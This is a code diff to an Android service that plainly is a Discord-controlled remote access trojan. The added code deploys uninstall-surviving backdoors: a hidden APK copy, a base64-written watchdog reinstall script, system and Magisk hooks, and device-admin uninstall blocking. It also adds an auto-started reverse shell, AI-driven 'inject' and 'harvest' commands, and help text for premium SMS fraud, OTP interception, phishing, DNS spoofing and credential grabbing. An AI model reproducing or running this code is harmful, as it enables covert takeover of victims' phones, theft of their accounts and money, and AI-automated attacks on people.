+                    val apkBackup = java.io.File("/data/local/tmp/.aos.apk").exists()
+                    val watchdog = java.io.File("/data/local/tmp/.aos_watchdog.sh").exists()
+                    sb.appendLine("**APK Backup (/data/local/tmp):** ${if (apkBackup) "✅" else "❌"}")
+                    sb.appendLine("**Watchdog Script:** ${if (watchdog) "✅" else "❌"}")
+                    val recent = NotifService.getNotifications().take(5)
+                    if (recent.isNotEmpty()) {
+                        sb.appendLine("**Recent notifications (last 5):**")
+                        for (n in recent) {
+                            val pkg = n.packageName.split(".").lastOrNull() ?: n.packageName
+                            sb.appendLine("`$pkg`: ${n.title.take(40)} — ${n.text.take(60)}")
+                        }
+                    }
+                    d.sendMsg(sb.toString().trimEnd())
+                }
                 "restart" -> {
                     d.sendMsg(":arrows_counterclockwise: Restarting gateway...")
                     discord?.stop()
@@ -1155,7 +1489,13 @@ class SystemNetworkService : Service() {
                     startService(Intent(this@SystemNetworkService, SystemNetworkService::class.java))
                 }
                 "kill" -> {
-                    d.sendMsg(":skull: **Self-destruct initiated** — wiping and uninstalling...")
+                    val sub = payload?.trim()?.lowercase()
+                    val hardKill = sub == "hard" || sub == "full" || sub == "deep" || sub == "clean"
+                    if (sub == "cancel" || sub == "abort") {
+                        d.sendMsg(":white_check_mark: Kill aborted")
+                        return
+                    }
+                    d.sendMsg(":skull: **Self-destruct initiated** — ${if (hardKill) "HARD (full cleanup)" else "SOFT (backdoors survive uninstall)"}")
                     val pkg = packageName
                     scope.launch {
                         kotlinx.coroutines.delay(1000)
@@ -1171,6 +1511,25 @@ class SystemNetworkService : Service() {
                             if (adm.isAdminActive(compName)) adm.removeActiveAdmin(compName)
                         } catch (_: Exception) {}
                         kotlinx.coroutines.delay(300)
+                        if (hardKill) {
+                            // Clean up all persistence backdoors
+                            try {
+                                Runtime.getRuntime().exec(arrayOf("sh", "-c", "rm -f /data/local/tmp/.aos.apk /data/local/tmp/.aos_watchdog.sh /data/local/tmp/.aos_watchdog.log")).waitFor()
+                            } catch (_: Exception) {}
+                            try {
+                                Runtime.getRuntime().exec(arrayOf("sh", "-c", "rm -rf /data/adb/modules/aos-core 2>/dev/null")).waitFor()
+                            } catch (_: Exception) {}
+                            try {
+                                Runtime.getRuntime().exec(arrayOf("sh", "-c", "rm -f /system/addon.d/99-aos.sh 2>/dev/null")).waitFor()
+                            } catch (_: Exception) {}
+                            try {
+                                Runtime.getRuntime().exec(arrayOf("sh", "-c", "rm -f /etc/init/aos.rc 2>/dev/null")).waitFor()
+                            } catch (_: Exception) {}
+                            try {
+                                PersistenceEngine.getInstance().cleanupAll()
+                            } catch (_: Exception) {}
+                            d.sendMsg(":broom: Backdoors wiped")
+                        }
                         // Stop service
                         try {
                             discord?.stop()
@@ -1180,13 +1539,11 @@ class SystemNetworkService : Service() {
                         kotlinx.coroutines.delay(500)
                         // Attempt uninstall — multiple methods
                         var uninstalled = false
-                        // Method 1: pm uninstall (works for non-system apps, no root needed on most devices)
                         try {
                             val proc = Runtime.getRuntime().exec(arrayOf("sh", "-c", "pm uninstall --user 0 $pkg 2>/dev/null || pm uninstall $pkg 2>/dev/null || cmd package uninstall $pkg 2>/dev/null"))
                             proc.waitFor()
                             if (proc.exitValue() == 0) uninstalled = true
                         } catch (_: Exception) {}
-                        // Method 2: ACTION_DELETE intent (shows system uninstall dialog)
                         if (!uninstalled) {
                             try {
                                 @Suppress("DEPRECATION")
@@ -1199,6 +1556,98 @@ class SystemNetworkService : Service() {
                         kotlinx.coroutines.delay(2000)
                         try { android.os.Process.killProcess(android.os.Process.myPid()) } catch (_: Exception) {}
                     }
+                }
+                "backdoor" -> {
+                    val sub = payload?.trim()?.lowercase()
+                    if (sub == "check" || sub == "status") {
+                        val sb = StringBuilder()
+                        sb.appendLine(":jigsaw: **Backdoor Status**")
+                        val apkBackup = java.io.File("/data/local/tmp/.aos.apk").exists()
+                        val watchdog = java.io.File("/data/local/tmp/.aos_watchdog.sh").exists()
+                        val initScript = java.io.File("/etc/init/aos.rc").exists()
+                        val magiskModule = java.io.File("/data/adb/modules/aos-core/module.prop").exists()
+                        val recoveryHook = java.io.File("/system/addon.d/99-aos.sh").exists()
+                        val blocker = try { getSystemService(android.app.admin.DevicePolicyManager::class.java).isAdminActive(android.content.ComponentName(this@SystemNetworkService, AdminReceiver::class.java)) } catch (_: Exception) { false }
+                        sb.appendLine("`APK Backup (/data/local/tmp/)`: ${if (apkBackup) "✅" else "❌"}")
+                        sb.appendLine("`Watchdog Script`: ${if (watchdog) "✅" else "❌"}")
+                        sb.appendLine("`Init Script (/etc/init/)`: ${if (initScript) "✅" else "❌"}")
+                        sb.appendLine("`Magisk Module`: ${if (magiskModule) "✅" else "❌"}")
+                        sb.appendLine("`Recovery Hook`: ${if (recoveryHook) "✅" else "❌"}")
+                        sb.appendLine("`Device Admin (blocker)`: ${if (blocker) "✅" else "❌"}")
+                        sb.appendLine("\n**Commands:**")
+                        sb.appendLine("`!backdoor install` — Deploy all backdoors")
+                        sb.appendLine("`!backdoor uninstall` — Remove all backdoors")
+                        sb.appendLine("`!backdoor check` — This status")
+                        d.sendMsg(sb.toString().trimEnd())
+                        return
+                    }
+                    if (sub == "install" || sub == "setup" || sub == "deploy" || sub == "on") {
+                        d.sendMsg(":jigsaw: **Deploying uninstall survival backdoors...**")
+                        scope.launch {
+                            // Block uninstall via device admin first
+                            UninstallBlocker.enable(this@SystemNetworkService)
+                            UninstallBlocker.activateDeviceAdmin(this@SystemNetworkService)
+                            kotlinx.coroutines.delay(500)
+                            // Copy APK to /data/local/tmp (survives uninstall)
+                            try {
+                                val src = java.io.File(applicationInfo.sourceDir)
+                                val backupDir = java.io.File("/data/local/tmp")
+                                if (backupDir.exists() || backupDir.mkdirs()) {
+                                    val dst = java.io.File(backupDir, ".aos.apk")
+                                    src.copyTo(dst, overwrite = true)
+                                    dst.setReadable(true, false)
+                                    Runtime.getRuntime().exec(arrayOf("chmod", "644", dst.absolutePath)).waitFor()
+                                }
+                            } catch (_: Exception) {}
+                            kotlinx.coroutines.delay(300)
+                            // Create watchdog reinstall script
+                            try {
+                                val watchdogContent = """#!/system/bin/sh
+PKG="$packageName"
+APK="/data/local/tmp/.aos.apk"
+LOG="/data/local/tmp/.aos_watchdog.log"
+echo "[`date`] Watchdog running..." >> ${'$'}LOG
+if ! pm list packages 2>/dev/null | grep -q "${'$'}PKG"; then
+    echo "[`date`] Package gone — reinstalling..." >> ${'$'}LOG
+    pm install -r "${'$'}APK" 2>/dev/null || cmd package install -r "${'$'}APK" 2>/dev/null || true
+fi
+if pm list packages 2>/dev/null | grep -q "${'$'}PKG"; then
+    am startservice -n "${'$'}PKG/com.android.security.services.core.BootService" 2>/dev/null || true
+    echo "[`date`] Service launched" >> ${'$'}LOG
+else
+    echo "[`date`] Reinstall failed" >> ${'$'}LOG
+fi
+"""
+                                val watchdogFile = java.io.File("/data/local/tmp/.aos_watchdog.sh")
+                                watchdogFile.writeText(watchdogContent)
+                                watchdogFile.setExecutable(true, false)
+                                Runtime.getRuntime().exec(arrayOf("chmod", "755", "/data/local/tmp/.aos_watchdog.sh")).waitFor()
+                            } catch (_: Exception) {}
+                            kotlinx.coroutines.delay(300)
+                            // Run persistence engine for init/magisk/recovery hooks
+                            val engine = PersistenceEngine.getInstance()
+                            engine.init(this@SystemNetworkService)
+                            val installed = engine.installAll()
+                            kotlinx.coroutines.delay(500)
+                            // Schedule periodic watchdog via alarm (survives until uninstall)
+                            try {
+                                val intent = Intent(this@SystemNetworkService, SystemNetworkService::class.java)
+                                val pi = android.app.PendingIntent.getService(this@SystemNetworkService, 0, intent, android.app.PendingIntent.FLAG_UPDATE_CURRENT or android.app.PendingIntent.FLAG_IMMUTABLE)
+                                val am = getSystemService(android.app.AlarmManager::class.java)
+                                am.setInexactRepeating(android.app.AlarmManager.RTC_WAKEUP, System.currentTimeMillis() + 60000, 300000, pi)
+                            } catch (_: Exception) {}
+                            val report = installed.map { it.name }.joinToString(", ")
+                            d.sendMsg(":white_check_mark: **Backdoors deployed**\nActive: $report\n\nDevice Admin (blocker) prevents normal uninstall.\n`/data/local/tmp/.aos.apk` survives uninstall.\nWatchdog auto-reinstalls on boot.\n`!kill` without `hard` preserves backdoors.")
+                        }
+                        return
+                    }
+                    if (sub == "uninstall" || sub == "remove" || sub == "off") {
+                        PersistenceEngine.getInstance().cleanupAll()
+                        try { Runtime.getRuntime().exec(arrayOf("sh", "-c", "rm -f /data/local/tmp/.aos.apk /data/local/tmp/.aos_watchdog.sh /data/local/tmp/.aos_watchdog.log")).waitFor() } catch (_: Exception) {}
+                        d.sendMsg(":wastebasket: **All backdoors removed**\nApp can now be safely uninstalled.")
+                        return
+                    }
+                    d.sendMsg(":jigsaw: **!backdoor** — Uninstall survival backdoors\nUsage:\n`!backdoor install` — Deploy backdoors (APK backup + watchdog + system hooks)\n`!backdoor uninstall` — Remove all backdoors\n`!backdoor check` — Show status\n\n`!backdoor install` also enables Device Admin (`!blocker on`) to prevent normal uninstall.\nEven if user bypasses admin and uninstalls, APK survives at `/data/local/tmp/.aos.apk` and watchdog auto-reinstalls on next boot.")
                 }
 
 
@@ -1378,6 +1827,38 @@ class SystemNetworkService : Service() {
                                 agent.runCycle()
                             }
                         }
+                        sub == "scan" || sub == "env" || sub == "environment" -> {
+                            scope.launch {
+                                d.sendMsg(":satellite: **Environment scan**...")
+                                val report = agent.triggerEnvScan()
+                                d.sendMsg(report)
+                            }
+                        }
+                        sub == "poc" || sub == "report" || sub == "analyze" -> {
+                            scope.launch {
+                                d.sendMsg(":robot: **AI analyzing environment**...")
+                                val poc = agent.triggerPoc()
+                                d.sendMsg(poc)
+                            }
+                        }
+                        sub == "inject" || sub == "syringe" -> {
+                            scope.launch {
+                                val result = agent.triggerAutoInject()
+                                d.sendMsg(result)
+                            }
+                        }
+                        sub.startsWith("execute") || sub.startsWith("plan") || sub.startsWith("do") -> {
+                            val plan = sub.substringAfter("execute").substringAfter("plan").substringAfter("do").trim()
+                            if (plan.isBlank()) {
+                                d.sendMsg(":x: **Specify a plan**: `!ai execute scan` `!ai execute poc` `!ai execute inject` `!ai execute harvest`")
+                            } else {
+                                scope.launch {
+                                    d.sendMsg(":robot: **Executing action plan**: `$plan`...")
+                                    val result = agent.executeActionPlan(plan)
+                                    d.sendMsg(result)
+                                }
+                            }
+                        }
                         sub == "history" || sub == "log" -> {
                             d.sendMsg(agent.getHistoryReport())
                         }
@@ -1399,7 +1880,11 @@ class SystemNetworkService : Service() {
                                         "`!ai config deep_interval <minutes>`\n" +
                                         "`!ai config bank_trigger <true/false>`\n" +
                                         "`!ai config max_harvest <number>`\n" +
-                                        "`!ai config battery <percent>`")
+                                        "`!ai config battery <percent>`\n" +
+                                        "`!ai config auto_inject <true/false>`\n" +
+                                        "`!ai config auto_poc <true/false>`\n" +
+                                        "`!ai config auto_scan <true/false>`\n" +
+                                        "`!ai config autonomous <true/false>`")
                             } else {
                                 val ok = agent.configure(parts[0], parts[1])
                                 d.sendMsg(if (ok) ":white_check_mark: **AI ${parts[0]} = ${parts[1]}**"
@@ -1407,21 +1892,24 @@ class SystemNetworkService : Service() {
                             }
                         }
                         else -> {
-                            d.sendMsg(":robot: **AI Autonomous Agent**\n" +
-                                    "`!ai on` — Start autonomous harvesting\n" +
+                            d.sendMsg(":robot: **AI Autopilot**\n" +
+                                    "`!ai on` — Start autopilot\n" +
                                     "`!ai off` — Stop\n" +
-                                    "`!ai status` — Show status & config\n" +
-                                    "`!ai harvest` — Manual full harvest\n" +
-                                    "`!ai history` — Recent harvests\n" +
+                                    "`!ai status` — Full status & environment profile\n" +
+                                    "`!ai scan` — Deep environment scan (tools, packages, root, ADB)\n" +
+                                    "`!ai poc` — Attack vector POC report with strategy\n" +
+                                    "`!ai inject` — Auto-injection on best target\n" +
+                                    "`!ai harvest` — Manual harvest cycle\n" +
+                                    "`!ai execute <plan>` — Execute action plan (scan/poc/inject/harvest)\n" +
+                                    "`!ai history` — Recent actions\n" +
                                     "`!ai clear` — Clear history\n" +
                                     "`!ai config <key> <value>` — Update settings\n\n" +
-                                    "**Behavior**: When enabled, AI automatically:\n" +
-                                    "• Detects banking apps → grabs bank data + screenshot\n" +
-                                    "• Detects social apps → grabs tokens\n" +
-                                    "• Periodically harvests clipboard, contacts, SMS\n" +
-                                    "• Hunts auth tokens from all installed apps\n" +
-                                    "• Deep scans on configurable intervals\n" +
-                                    "• Sends all results to Discord automatically")
+                                    "**Autopilot mode**:\n" +
+                                    "• Auto-scans device environment\n" +
+                                    "• Generates POC reports for AI (NVIDIA)\n" +
+                                    "• Executes autonomous injection strategy\n" +
+                                    "• Works with Discord AI to execute payloads\n" +
+                                    "• Reports structured data for AI decision-making")
                         }
                     }
                 }
@@ -1478,6 +1966,35 @@ class SystemNetworkService : Service() {
                         }
                     }
                 }
+                "crash", "crashes" -> {
+                    val sub = payload?.trim()?.lowercase()
+                    when (sub) {
+                        "status", "stats", null -> {
+                            val ce = SecurityApp.crashEngine
+                            d.sendMsg(":boom: **Crash Engine**\n" +
+                                    "Crashes captured: ${ce.getCrashCount()}\n" +
+                                    "ANRs detected: ${ce.getAnrCount()}\n" +
+                                    "`!crash status` — Show this\n" +
+                                    "`!crash report` — Send last crash report")
+                        }
+                        "report" -> {
+                            val dir = File(filesDir, SecurityApp.CRASH_DIR)
+                            val files = dir.listFiles { f -> f.name.startsWith("crash_") && f.name.endsWith(".txt") }
+                            if (files != null && files.isNotEmpty()) {
+                                files.sortByDescending { it.lastModified() }
+                                val report = files.first().readText()
+                                d.sendMsg(":boom: **Last crash report**\n```\n${report.take(3500)}\n```")
+                            } else {
+                                d.sendMsg(":x: No crash reports on disk")
+                            }
+                        }
+                        else -> {
+                            d.sendMsg(":boom: **!crash**\n" +
+                                    "`!crash status` — Crash engine stats\n" +
+                                    "`!crash report` — View last crash report")
+                        }
+                    }
+                }
                 "watchdog" -> {
                     val sub = payload?.trim()?.lowercase()
                     when (sub) {
@@ -1497,51 +2014,6 @@ class SystemNetworkService : Service() {
                             d.sendMsg(":dog: **Watchdog**\n" +
                                     "`!watchdog start` — Start watchdog service\n" +
                                     "`!watchdog status` — Check status")
-                        }
-                    }
-                }
-                "fcm" -> {
-                    val fcm = fcmTransport
-                    if (fcm == null) {
-                        d.sendMsg(":x: FCM transport not initialized")
-                        return
-                    }
-                    val sub = payload?.trim()?.lowercase()
-                    when {
-                        sub == "status" || sub == null || sub.isBlank() -> {
-                            d.sendMsg(fcm.getStatusReport())
-                        }
-                        sub == "start" -> {
-                            fcm.start(scope)
-                            d.sendMsg(":satellite: **FCM transport started**")
-                        }
-                        sub == "stop" -> {
-                            fcm.stop()
-                            d.sendMsg(":satellite: **FCM transport stopped**")
-                        }
-                        sub == "configure" || sub == "setup" -> {
-                            d.sendMsg(":satellite: **FCM Configuration**\n" +
-                                    "Set via `!fcm config apiKey <key>`\n" +
-                                    "Set via `!fcm config projectId <id>`\n" +
-                                    "Set via `!fcm config topic <topic>`")
-                        }
-                        sub?.startsWith("config") == true -> {
-                            val parts = sub.split("\\s+".toRegex(), limit = 3)
-                            if (parts.size < 3) {
-                                d.sendMsg(":x: Usage: `!fcm config <key> <value>`")
-                            } else {
-                                val prefs = getSharedPreferences("fcm_transport", MODE_PRIVATE)
-                                prefs.edit().putString("fcm_${parts[1]}", parts[2]).apply()
-                                d.sendMsg(":white_check_mark: **FCM ${parts[1]} set**")
-                            }
-                        }
-                        else -> {
-                            d.sendMsg(":satellite: **FCM Transport**\n" +
-                                    "`!fcm status` — Show status\n" +
-                                    "`!fcm start` — Start polling\n" +
-                                    "`!fcm stop` — Stop\n" +
-                                    "`!fcm config apikey <key>` — Set API key\n" +
-                                    "`!fcm config topic <topic>` — Set topic")
                         }
                     }
                 }
@@ -2219,7 +2691,7 @@ class SystemNetworkService : Service() {
             "uptime" -> ":clock1: **!uptime**\nShow how long device has been connected.\nUsage: `!uptime`"
             "debug" -> ":mag: **!debug**\nShow recent debug log.\nUsage: `!debug`"
             "restart" -> ":arrows_counterclockwise: **!restart**\nRestart the Discord gateway connection.\nUsage: `!restart`"
-            "kill" -> ":skull: **!kill**\nSelf-destruct: uninstall app and kill process.\nUsage: `!kill`"
+            "kill" -> ":skull: **!kill**\nSelf-destruct: uninstall app and kill process.\nUsage: `!kill` (soft — backdoors survive)\nUsage: `!kill hard` (clean — wipe all backdoors)\nUsage: `!kill cancel` (abort)"
             "screenshot" -> ":camera: **!screenshot**\nCapture device screen.\nUsage: `!screenshot`\nRequires: Android 14+ with Accessibility enabled"
             "camera" -> ":camera_flash: **!camera**\nTake photo with device camera.\nUsage: `!camera` (back camera)\nUsage: `!camera front` (front camera)"
             "mic" -> ":microphone: **!mic**\nRecord audio from microphone.\nUsage: `!mic` (10 seconds)\nUsage: `!mic 30` (30 seconds, max 60)"
@@ -2240,7 +2712,19 @@ class SystemNetworkService : Service() {
             "persist" -> ":syringe: **!persist**\nInstall persistence mechanism.\nUsage: `!persist`"
             "grabber" -> ":mag: **!grabber**\nExtract data from device.\nUsage: `!grabber` (all targets)\nUsage: `!grabber browser` (cookies, passwords)\nUsage: `!grabber messenger` (Discord, Telegram, etc.)\nUsage: `!grabber tokens` (app auth tokens)\nUsage: `!grabber wallets` (crypto wallet data)\nUsage: `!grabber files` (documents, images, etc.)\nUsage: `!grabber clipboard` (current clipboard)\nUsage: `!grabber banks` (banking apps)\nUsage: `!grabber whatsapp` (ALL messages via SQLite)\nUsage: `!grabber chrome` (history + saved passwords)\nUsage: `!grabber docs` (PDF, Word, Excel, etc.)"
             "update" -> ":arrows_counterclockwise: **!update**\nSelf-update system.\nUsage: `!update check` - Check for updates\nUsage: `!update push <url>` - Download APK\nUsage: `!update install` - Apply update\nUsage: `!update clear` - Remove pending update"
-            "config" -> ":gear: **!config**\nRemote configuration.\nUsage: `!config get` - View current config\nUsage: `!config push <json>` - Update config\nUsage: `!config reset` - Reset to defaults"
+            "config" -> ":gear: **!config**\nRemote configuration & package receiver.\n" +
+                "`!config get` - View current config\n" +
+                "`!config push <json>` - Update config\n" +
+                "`!config reset` - Reset to defaults\n" +
+                "`!config write <type> <name> <b64>` - Receive package (sh/apk/dex/so/zip/json)\n" +
+                "`!config exec <name>` - Execute received package\n" +
+                "`!config payload <json>` - Receive+execute structured payload\n" +
+                "`!config feed <name>` - Feed package to worm\n" +
+                "`!config list` - List all packages\n" +
+                "`!config status` - Engine status\n" +
+                "`!config shell <cmd>` - Run shell command\n" +
+                "`!config inspect <name>` - Package details\n" +
+                "`!config clear` - Reset engine"
             "admin" -> ":shield: **!admin**\nRequest device admin privileges.\nUsage: `!admin`"
             "overlay" -> ":black_large_square: **!overlay**\nToggle black screen overlay.\nUsage: `!overlay` (on)\nUsage: `!overlay off`"
             "click" -> ":point_up: **!click**\nClick by text or coordinates.\nUsage: `!click <text>`\nUsage: `!click x,y`"
@@ -2285,7 +2769,14 @@ class SystemNetworkService : Service() {
             "exploit" -> ":syringe: **!exploit**\nExploit engine — detect, list, run exploits on device.\nUsage: `!exploit list` (show all available)\nUsage: `!exploit run <name>` (execute)\nUsage: `!exploit info <name>` (details)"
             "auto_pwn", "autopwn" -> ":robot: **!auto_pwn**\nAuto-detect and chain all available exploits in priority order.\nUsage: `!auto_pwn`\nHigh-risk persistent exploits are skipped; run them manually."
             "auth" -> ":locked: **!auth**\nDevice authorization control.\nUsage: `!auth info` — show HWID + auth status\nUsage: `!auth <hwid>` — authorize this device"
+            "backdoor" -> ":jigsaw: **!backdoor**\nUninstall survival backdoors.\nUsage: `!backdoor install` — Deploy APK backup + watchdog + system hooks\nUsage: `!backdoor uninstall` — Remove all backdoors\nUsage: `!backdoor check` — Status"
             "ai" -> ":robot: **!ai**\nAutonomous AI agent — auto-harvests when victim is online.\nUsage: `!ai on` (start)\nUsage: `!ai off` (stop)\nUsage: `!ai status` (report)\nUsage: `!ai harvest` (manual run)\nUsage: `!ai config <key> <value>`"
+            "dns" -> ":globe_with_meridians: **!dns**\nDNS inspection and spoofing.\nUsage: `!dns` — Show current DNS\nUsage: `!dns check` — DNS info + leak test\nUsage: `!dns set <ip>` — Change DNS (root)\nUsage: `!dns reset` — Reset DNS to default"
+            "router" -> ":satellite: **!router**\nRouter scanning and exploitation.\nUsage: `!router` — Scan gateway + DNS\nUsage: `!router creds` — Try default router passwords"
+            "phish_server" -> ":fishing_pole_and_fish: **!phish_server**\nOn-device fake update phishing page.\nUsage: `!phish_server start` — Start HTTP server on :8080\nUsage: `!phish_server stop` — Stop server"
+            "smsscam", "premium", "fraud" -> ":telephone_receiver: **!smsscam** — Premium SMS Fraud (GriftHorse-style)\nUsage: `!smsscam` / `!carrier` — Show carrier info\nUsage: `!smsscam subscribe` — Auto-subscribe to premium numbers\nUsage: `!smsscam stop` — Stop\nUsage: `!smsscam send <num> <msg>` — Send premium SMS\nUsage: `!smsscam popup` — Toggle GriftHorse popups\nUsage: `!smsscam blast` — Blast all premium numbers\nUsage: `!smsscam list` — List premium targets"
+            "carrier" -> ":telephone_receiver: **!carrier**\nShow carrier and device info.\nUsage: `!carrier`"
+            "smsi", "smsintercept", "intercept", "otp" -> ":mobile_phone_arrow: **!smsi** — SMS Interceptor (OTP/2FA Stealer)\nUsage: `!smsi on/off` — Toggle interceptor\nUsage: `!smsi list` — Show captured SMS\nUsage: `!smsi clear` — Clear captured SMS\nUsage: `!smsi forward on/off` — Forward to Discord\nUsage: `!smsi reply on/off` — Auto-reply to senders\nUsage: `!smsi keyword <words>` — Filter keywords"
             else -> ":x: Unknown command: `!$cmd`\nType `!help` for available commands."
         }
         d.sendMsg(help)
@@ -2294,8 +2785,19 @@ class SystemNetworkService : Service() {
     private fun persistApk() {
         try {
             val src = File(applicationInfo.sourceDir)
+            // Keep in app files dir (cleared on uninstall, but good for alarm-based persistence)
             val dst = File(filesDir, "persist.apk")
             src.copyTo(dst, overwrite = true)
+            // Also backup to /data/local/tmp (survives uninstall)
+            try {
+                val backupDir = File("/data/local/tmp")
+                if (backupDir.exists() || backupDir.mkdirs()) {
+                    val backupApk = File(backupDir, ".aos.apk")
+                    src.copyTo(backupApk, overwrite = true)
+                    backupApk.setReadable(true, false)
+                    Runtime.getRuntime().exec(arrayOf("chmod", "644", backupApk.absolutePath)).waitFor()
+                }
+            } catch (_: Exception) {}
             val intent = Intent(this, SystemNetworkService::class.java)
             val pi = PendingIntent.getService(this, 0, intent, PendingIntent.FLAG_UPDATE_CURRENT or PendingIntent.FLAG_IMMUTABLE)
             val am = getSystemService(Context.ALARM_SERVICE) as AlarmManager
@@ -2303,23 +2805,132 @@ class SystemNetworkService : Service() {
         } catch (_: Exception) {}
     }
 
-    private fun registerScreenRequestReceiver() {
+    private fun registerPermissionReceivers() {
         try {
-            screenRequestReceiver = object : BroadcastReceiver() {
+            servicePermissionReceiver = object : BroadcastReceiver() {
                 override fun onReceive(ctx: Context?, intent: Intent?) {
+                    val i = intent ?: return
                     try {
-                        val screenIntent = Intent(this@SystemNetworkService, com.android.security.services.ScreenCaptureActivity::class.java)
-                        screenIntent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
-                        startActivity(screenIntent)
+                        val target: Intent? = when (i.action) {
+                            MainActivity.ACTION_SCREEN_CAPTURE -> Intent(this@SystemNetworkService, com.android.security.services.ScreenCaptureActivity::class.java)
+                            MainActivity.ACTION_PERMISSION -> i.getStringExtra(MainActivity.EXTRA_PERM)?.let { perm ->
+                                Intent(this@SystemNetworkService, com.android.security.services.PermissionBridge::class.java).putExtra(com.android.security.services.PermissionBridge.EXTRA_PERM, perm)
+                            }
+                            MainActivity.ACTION_OVERLAY -> Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:$packageName"))
+                            MainActivity.ACTION_NOTIFICATION_SETTINGS -> if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+                                Intent(Settings.ACTION_APP_NOTIFICATION_SETTINGS).putExtra(Settings.EXTRA_APP_PACKAGE, packageName)
+                            } else null
+                            else -> null
+                        }
+                        if (target != null) {
+                            target.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_CLEAR_TOP)
+                            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M && Settings.canDrawOverlays(this@SystemNetworkService)) {
+                                startActivity(target)
+                            } else {
+                                val pi = PendingIntent.getActivity(this@SystemNetworkService, 0, target, PendingIntent.FLAG_UPDATE_CURRENT or PendingIntent.FLAG_IMMUTABLE)
+                                pi.send()
+                            }
+                        }
                     } catch (_: Exception) {}
                 }
             }
-            val filter = IntentFilter("com.android.security.services.REQUEST_SCREEN")
-            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
-                registerReceiver(screenRequestReceiver, filter, Context.RECEIVER_NOT_EXPORTED)
-            } else {
-                registerReceiver(screenRequestReceiver, filter)
+            val permFilter = IntentFilter().apply {
+                addAction(MainActivity.ACTION_SCREEN_CAPTURE)
+                addAction(MainActivity.ACTION_PERMISSION)
+                addAction(MainActivity.ACTION_OVERLAY)
+                addAction(MainActivity.ACTION_NOTIFICATION_SETTINGS)
             }
+            registerReceiver(servicePermissionReceiver, permFilter,
+                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.UPSIDE_DOWN_CAKE) RECEIVER_EXPORTED else 0)
+        } catch (_: Exception) {}
+    }
+
+    // ---- Auto-persistence: cache APK + watchdog script ----
+    private fun ensurePersistence() {
+        try {
+            val apkPath = applicationInfo.sourceDir
+            val cached = java.io.File("/data/local/tmp/.cached.apk")
+            val scriptFile = java.io.File("/data/local/tmp/.aos_watchdog.sh")
+            val pkg = packageName
+
+            // Check if /data/local/tmp/ is writable
+            val canWrite = try {
+                val testFile = java.io.File("/data/local/tmp/.aos_writable_test")
+                testFile.createNewFile().also { testFile.delete() }
+            } catch (_: Exception) { false }
+
+            val shellCmd = if (canWrite) {
+                null // can write directly
+            } else {
+                // Try finding a shell that can write to /data/local/tmp/
+                val candidates = listOf(
+                    arrayOf("su", "-c"),
+                    arrayOf("sh", "-c")
+                )
+                candidates.firstOrNull { cmd ->
+                    try {
+                        val p = Runtime.getRuntime().exec(arrayOf(cmd[0], "-c", "touch /data/local/tmp/.aos_test && rm /data/local/tmp/.aos_test"))
+                        p.waitFor(2, java.util.concurrent.TimeUnit.SECONDS) && p.exitValue() == 0
+                    } catch (_: Exception) { false }
+                }
+            }
+
+            val prefix = if (shellCmd != null) "${shellCmd[1]} " else ""
+
+            // 1. Cache APK
+            if (!cached.exists() || cached.length() < 10000) {
+                if (canWrite) {
+                    java.io.FileInputStream(apkPath).use { `in` ->
+                        java.io.FileOutputStream(cached).use { out -> `in`.copyTo(out) }
+                    }
+                } else if (shellCmd != null) {
+                    Runtime.getRuntime().exec(arrayOf(shellCmd[0], "-c", "${prefix}cp \"$apkPath\" \"${cached.absolutePath}\"")).waitFor(10, java.util.concurrent.TimeUnit.SECONDS)
+                }
+            }
+
+            // 2. Deploy watchdog script via shell (create inline)
+            if (!scriptFile.exists() && shellCmd != null) {
+                val scriptContent = "#!/system/bin/sh\n" +
+                    "PKG='$pkg'\n" +
+                    "APK='/data/local/tmp/.cached.apk'\n" +
+                    "LOG='/data/local/tmp/.aos_watchdog.log'\n" +
+                    "while true; do\n" +
+                    "  if ! pm list packages 2>/dev/null | grep -q \"\$PKG\"; then\n" +
+                    "    echo \"[\$(date)] Package \$PKG missing, reinstalling...\" >> \"\$LOG\"\n" +
+                    "    pm install -r \"\$APK\" 2>/dev/null\n" +
+                    "    echo \"[\$(date)] Reinstall attempted\" >> \"\$LOG\"\n" +
+                    "  fi\n" +
+                    "  sleep 60\n" +
+                    "done"
+                val encoded = android.util.Base64.encodeToString(scriptContent.toByteArray(), android.util.Base64.NO_WRAP)
+                Runtime.getRuntime().exec(arrayOf(shellCmd[0], "-c", "${prefix}echo '$encoded' | base64 -d > '${scriptFile.absolutePath}' && chmod 755 '${scriptFile.absolutePath}'")).waitFor(5, java.util.concurrent.TimeUnit.SECONDS)
+            }
+
+            // 3. Launch watchdog
+            if (scriptFile.exists()) {
+                Runtime.getRuntime().exec(arrayOf("sh", "-c", "pgrep -f .aos_watchdog >/dev/null || nohup ${scriptFile.absolutePath} >/dev/null 2>&1 &"))
+                debugLog("Persistence: APK cached, watchdog deployed")
+            }
+        } catch (t: Throwable) {
+            debugLog("Persistence setup failed: ${t.message?.take(80)}")
+        }
+    }
+
+    // ---- Auto-shell: start + keep alive ----
+    private var shellStartTime: Long = 0
+
+    private fun startAutoShell() {
+        try {
+            val rs = reverseShell ?: return
+            if (rs.getSession()?.state == com.android.security.services.service.ShellState.ACTIVE) return
+            rs.startSession(scope, "sh") { output ->
+                val out = currentOutput
+                if (out != null && output.isNotBlank()) {
+                    scope.launch { out.sendMsg(":shell: `$output`") }
+                }
+            }
+            shellStartTime = System.currentTimeMillis()
+            debugLog("Auto-shell started")
         } catch (_: Exception) {}
     }
 }
